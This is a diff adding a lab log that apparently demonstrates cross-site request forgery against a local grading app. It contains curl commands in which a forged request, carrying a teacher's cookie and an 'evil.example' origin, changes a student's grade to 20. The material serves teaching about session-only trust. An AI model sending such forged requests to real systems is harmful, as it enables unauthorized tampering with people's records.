@@ -1,0 +1,17 @@
+﻿# Part 1 - the server trusts the cookie alone (no form, no page, no NotesApp)
+# teacher logs in and keeps the cookie
+#   curl -c teacher.jar -d "username=prof.turing&password=teach123" http://127.0.0.1:8080/login
+teacher login: HTTP 302
+# a "change grade" request with only the cookie, even claiming another origin
+#   curl -b teacher.jar -H "Origin: http://evil.example" \
+#        --data-urlencode note_id=10 --data-urlencode grade=20 \
+#        --data-urlencode "comment=Perfect work." http://127.0.0.1:8080/grades
+forged request: HTTP 302   (302 = accepted, saved, redirect to the teacher page)
+# eve logs in and reads her own dashboard
+#   curl -b eve.jar http://127.0.0.1:8080/dashboard
+eve login: HTTP 302 ; eve dashboard: HTTP 200
+# note 10 is eve's Mathematics grade (id 10 = eve, seed grade 9.1):
+#   <td>20.0</td>
+#   <td>Perfect work.</td>
+#
+# The server never asked where the request came from. A valid cookie was enough.
